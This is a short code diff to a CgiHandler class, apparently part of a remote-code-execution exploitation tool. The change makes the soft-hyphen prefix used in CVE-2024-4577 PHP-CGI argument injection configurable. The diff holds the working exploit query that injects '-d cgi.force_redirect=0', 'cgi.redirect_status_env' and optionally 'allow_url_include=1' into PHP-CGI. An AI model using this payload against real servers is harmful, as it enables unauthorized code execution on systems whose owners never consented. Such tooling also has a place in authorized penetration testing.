@@ -306,8 +306,9 @@ class CgiHandler(BaseRceHandler):
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
-        self.soft_hyphen = (
-            'CVE-2024-4577' in self.finding.technique_type)
+        is_4577 = 'CVE-2024-4577' in self.finding.technique_type
+        self.first_d = (self.finding.extra.get(
+            'soft_hyphen_prefix', '%ADd') if is_4577 else '-d')
         self.cgi_path = self.finding.extra.get('cgi_path', '')
         self._use_input = False
 
@@ -326,8 +327,7 @@ class CgiHandler(BaseRceHandler):
         return False
 
     def _build_cgi_query(self, value, need_url_include=False):
-        first_d = '%ADd' if self.soft_hyphen else '-d'
-        q = (f'{first_d}+cgi.force_redirect%3d0'
+        q = (f'{self.first_d}+cgi.force_redirect%3d0'
              f'+-d+cgi.redirect_status_env')
         if need_url_include:
             q += '+-d+allow_url_include%3d1'
